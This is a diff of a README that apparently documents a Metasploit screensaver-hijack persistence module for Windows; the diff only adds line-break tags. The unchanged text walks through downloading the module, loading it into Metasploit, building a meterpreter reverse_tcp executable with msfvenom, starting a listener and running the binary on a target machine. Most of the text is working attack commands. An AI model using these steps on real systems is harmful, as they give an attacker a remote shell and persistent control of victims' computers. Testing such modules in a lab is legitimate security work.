@@ -3,43 +3,51 @@
 - download metasploit post-module
 
       wget https://raw.githubusercontent.com/r00t-3xp10it/msf-auxiliarys/master/windows/hijack/SCRNSAVE_T1180_persistence.rb
-  
+
+<br />
   
 - copy module to metasploit databse
 
       path=$(locate modules/post/windows/escalate | grep -v '\doc' | grep -v '\documentation' | head -n 1)
       sudo cp SCRNSAVE_T1180_persistence.rb $path/SCRNSAVE_T1180_persistence.rb
-  
+
+<br />
   
 - start postgresql
 
       sudo service postgresql start
-  
-  
+
+<br />
+
 - rebuild msfdb database
 
       sudo msfdb reinit
-  
+
+<br />
   
 - reload SCRNSAVE_T1180_persistence into msfdb
 
       sudo msfconsole -x 'db_status;reload_all;exit -y'
-   
+
+<br />
    
 - Build payload to test post-module (remmenber to input your ip adrress into LHOST=)
 
       sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.11 LPORT=666 -f exe -o binary.exe
-  
-  
+
+<br />
+
 - start multi-handler to recive the connection (remmenber to input your ip adrress into LHOST=)
 
       sudo msfconsole -q -x 'use exploit/multi/handler; set payload windows/meterpreter/reverse_tcp; set LHOST 192.168.1.11; set LPORT 666; exploit'
+
+<br />
   
 - copy binary.exe to target windows machine.. and execute it..<br />
 
       Im going to copy mine to: C:\Users\pedro\Desktop\binary.exe
 
-<br /><br /><br />
+<br /><br /><br /><br />
 
   ############################ TEST POST-MODULE ##############################
   
